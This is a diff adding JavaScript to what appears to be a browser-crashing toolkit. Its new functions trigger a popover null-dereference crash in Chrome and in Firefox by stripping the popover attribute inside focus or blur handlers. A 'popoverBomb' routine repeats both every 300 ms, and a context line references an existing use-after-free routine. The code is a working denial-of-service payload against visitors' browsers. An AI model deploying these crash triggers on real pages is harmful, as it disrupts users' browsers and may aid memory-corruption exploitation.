@@ -102,4 +102,54 @@
             CC.try(uafForOf);
         });
     };
+
+    // showPopover null deref after the blur handler strips the popover attribute
+    function popoverChrome() {
+        try {
+            const host = document.createElement('div');
+            const btn = document.createElement('button');
+            btn.textContent = 'x';
+            const pop = document.createElement('div');
+            pop.setAttribute('popover', '');
+            const inp = document.createElement('input');
+            inp.setAttribute('autofocus', '');
+            pop.appendChild(inp);
+            host.appendChild(btn);
+            host.appendChild(pop);
+            document.body.appendChild(host);
+
+            btn.focus();
+            btn.addEventListener('blur', function () {
+                try { pop.removeAttribute('popover'); } catch (e) {}
+            }, { once: true });
+
+            try { pop.showPopover(); } catch (e) {}
+            CC.later(120, function () { try { host.remove(); } catch (e) {} });
+        } catch (e) {}
+    }
+
+    function popoverFirefox() {
+        try {
+            const pop = document.createElement('div');
+            pop.setAttribute('popover', '');
+            const inp = document.createElement('input');
+            inp.setAttribute('autofocus', '');
+            pop.appendChild(inp);
+            document.body.appendChild(pop);
+
+            inp.addEventListener('focus', function () {
+                try { pop.removeAttribute('popover'); } catch (e) {}
+            }, { once: true });
+
+            try { pop.showPopover(); } catch (e) {}
+            CC.later(120, function () { try { pop.remove(); } catch (e) {} });
+        } catch (e) {}
+    }
+
+    CC.popoverBomb = function () {
+        CC.every(300, function () {
+            CC.try(popoverChrome);
+            CC.try(popoverFirefox);
+        });
+    };
 })();
